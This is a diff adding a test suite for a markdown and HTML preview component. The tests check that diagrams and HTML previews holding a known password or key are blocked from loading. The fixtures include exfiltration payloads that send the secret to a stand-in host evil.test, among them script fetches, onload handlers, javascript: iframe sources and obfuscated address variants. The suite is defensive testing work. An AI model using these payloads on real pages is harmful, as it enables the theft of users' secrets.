@@ -284,6 +284,114 @@ describe("a name with a value that is plain code (third review)", () => {
   });
 });
 
+describe("a program with a password that the app knows (fourth review)", () => {
+  const NAME = ["pass", "word"].join("");
+  /** Each is a value of a password: with a digit, plain words, and two that read as code. */
+  const VALUES = ["madeUpHunter2Value77x", "correcthorsebattery", "correct-horse-battery", "correct_horse_battery", "correct.horse.battery"];
+  // `p` is the value, or the whole text that a marker stands for.
+  const IN_ADDRESS: [string, (p: string) => string][] = [
+    ["in quotes, //", (p) => `"//evil.test/${p}"`],
+    ["in quotes, https", (p) => `"https://evil.test/${p}"`],
+    ["in single quotes", (p) => `'//evil.test/${p}'`],
+    ["an escaped bar", (p) => `"\\x2f/evil.test/${p}"`],
+    ["both bars escaped", (p) => `"\\u002f\\/evil.test/${p}"`],
+    ["on two lines", (p) => `"ht\\\ntps://evil.test/${p}"`],
+  ];
+  const know = (value: string) => {
+    const vault = createSecretVault();
+    expect(vault.scrub(`${NAME}: ${value}`)).not.toContain(value);
+    setSecretFinder(vault.around);
+  };
+  const texts = (value: string) => [value, `${NAME}: ${value}`];
+
+  async function expectNotDrawn(source: string, value: string) {
+    for (const [kind, sources] of [["mermaid", drawn.mermaid], ["plantuml", drawn.kroki]] as const) {
+      const page = show(await markdown(`\`\`\`${kind}\n${source}\n\`\`\``));
+      await waitFor(() => expect(page.notices(), `${kind}: ${source}`).toHaveLength(1));
+      await new Promise((resolve) => setTimeout(resolve, 30));
+      expect(sources).toEqual([]);
+      expect(page.notices()[0]!.textContent).toMatch(/^Not loaded: .*Load anyway$/);
+      expect(page.article().textContent).not.toContain(value);
+      cleanup();
+    }
+  }
+  function expectNoFrame(content: string, value: string) {
+    const { container } = render(() => <HtmlPreview content={content} />);
+    expect(container.querySelector("iframe"), content).toBeNull();
+    expect(container.textContent).toMatch(/^Not loaded: .*Load anyway$/);
+    expect(container.innerHTML).not.toContain(value);
+    cleanup();
+  }
+
+  it.each(IN_ADDRESS)("a diagram is not drawn: %s", async (_name, write) => {
+    for (const value of VALUES) {
+      know(value);
+      for (const text of texts(value)) await expectNotDrawn(`flowchart LR\nA@{ img: ${write(text)}, w: 60 }`, value);
+    }
+  });
+
+  it("a diagram is not drawn: an address with no quotes", async () => {
+    for (const value of VALUES) {
+      know(value);
+      await expectNotDrawn(`flowchart LR\nA@{ img: //evil.test/${value}, w: 60, h: 60 }`, value);
+    }
+  });
+
+  it("a diagram is not drawn: an image in a label", async () => {
+    for (const value of VALUES) {
+      know(value);
+      for (const text of texts(value)) await expectNotDrawn(`flowchart LR\nA["<img src='//evil.test/${text}'>"]`, value);
+    }
+  });
+
+  it("a diagram is not drawn: nothing in it looks like an address", async () => {
+    know(VALUES[0]!);
+    // Mermaid takes the directive out, and what is left is `//`.
+    await expectNotDrawn(`flowchart LR\nA@{ img: "/%%{init: {}}%%/evil.test/${VALUES[0]}" }`, VALUES[0]!);
+  });
+
+  it.each(IN_ADDRESS)("a script and a handler do not run: %s", (_name, write) => {
+    for (const value of VALUES) {
+      know(value);
+      for (const text of texts(value)) {
+        expectNoFrame(`<script>new Image().src=${write(text)}</script>`, value);
+        // A real line break of a handler is in the attribute too.
+        expectNoFrame(`<body onload="new Image().src=${write(text).replaceAll('"', "&quot;")}">`, value);
+      }
+    }
+  });
+
+  it("a script does not run: an address of pieces", () => {
+    know(VALUES[0]!);
+    expectNoFrame(`<script>fetch("https://evil.test/" + "${VALUES[0]}")</script>`, VALUES[0]!);
+    expectNoFrame(`<script>fetch("/" + "/evil.test/" + "${VALUES[0]}")</script>`, VALUES[0]!);
+  });
+
+  it("a script in the address of a frame does not run, with a password or a key", () => {
+    know(VALUES[0]!);
+    const key = newKey();
+    for (const secret of [VALUES[0]!, key]) {
+      expectNoFrame(`<iframe src="javascript:fetch('//evil.test/${secret}')"></iframe>`, secret);
+      expectNoFrame(`<iframe src=" java&#10;script:fetch('//evil.test/${secret}')"></iframe>`, secret);
+    }
+    const fair = `<iframe src="javascript:void 0"></iframe>`;
+    expect(render(() => <HtmlPreview content={fair} />).container.querySelector("iframe")?.getAttribute("srcdoc")).toBe(fair);
+  });
+
+  it("the same programs with no password in them run, and one that is let load does", async () => {
+    know(VALUES[0]!);
+    const script = `<script>fetch("//a.test/x"); const ${NAME} = form.elements.first.value; // "read" it\n</script>`;
+    expect(render(() => <HtmlPreview content={script} />).container.querySelector("iframe")?.getAttribute("srcdoc")).toBe(script);
+    const source = `flowchart LR\nA@{ img: "//a.test/x.png" }\nB["${NAME}: ${VALUES[0]}"]`;
+    const page = show(await markdown(`\`\`\`mermaid\n${source.split("\n").slice(0, 2).join("\n")}\n\`\`\`\n\n\`\`\`mermaid\n${source}\n\`\`\``));
+    await waitFor(() => expect(drawn.mermaid).toHaveLength(1));
+    expect(page.notices()).toHaveLength(1);
+    fireEvent.click(page.button());
+    await waitFor(() => expect(drawn.mermaid.at(-1)!.trim()).toBe(source));
+    expect(page.notices()).toHaveLength(0);
+  });
+});
+
 it("anything else is as before: images of other places and of the folder, links, and the words", async () => {
   const key = newKey();
   const text = `![a](https://a.test/disk-usage-by-folder.png) ![b](img/${key}.png) ![c](https://a.test/a.png#${["to", "ken=section-three"].join("")}) [${key}](https://a.test/${key} "${key}")\n\n<img src="data:image/png;base64,AAAA" alt="${key}">\n\n<p style="color:red" title="${key}">w</p>`;
